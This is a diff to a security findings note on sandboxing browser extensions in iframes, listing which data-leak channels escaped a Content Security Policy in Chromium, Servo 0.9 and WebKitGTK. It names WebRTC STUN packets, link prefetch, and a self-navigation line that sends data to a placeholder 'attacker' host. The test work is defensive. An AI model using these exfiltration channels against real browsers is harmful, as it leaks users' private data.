@@ -39,7 +39,7 @@ From inside the extension (`public/attacks.js`), judged by what reached the atta
    - Chromium: `RTCPeerConnection` sends STUN packets to any host and port, CSP or not (3 packets reached the canary).
    - Servo 0.9: `<link rel=prefetch>` ignores `default-src 'none'`, and the app page's `frame-src 'self'` is not applied when the frame navigates itself, so `location = 'https://attacker/?data=...'` works. Chromium and WebKitGTK block that navigation through the app page's `frame-src`.
    - Deleting `RTCPeerConnection` from the frame's globals would not help: a same-origin `about:blank` child frame brings a fresh copy.
-   So the raw-DOM escape hatch cannot be offered to sandboxed extensions with a network promise. Recommendation: in 0.3 only trusted extensions get their own DOM.
+   So the raw-DOM escape hatch cannot be offered to sandboxed extensions with a network promise. The owner decided on 2026-12-22: only trusted extensions get their own DOM.
 2. **The sandbox attribute alone protects app data in all three engines** (`frame-nocsp`): no DOM, storage or cookie access, app API responses unreadable, no write applied. But it leaks to the network freely, so the CSP is required, not optional.
 3. **The CSP `sandbox` header alone isolates too** (`header-only`), so opening the frame URL directly gives an opaque origin, not the app's.
 4. **Servo 0.9 quirks**, all failing closed, all worked around:
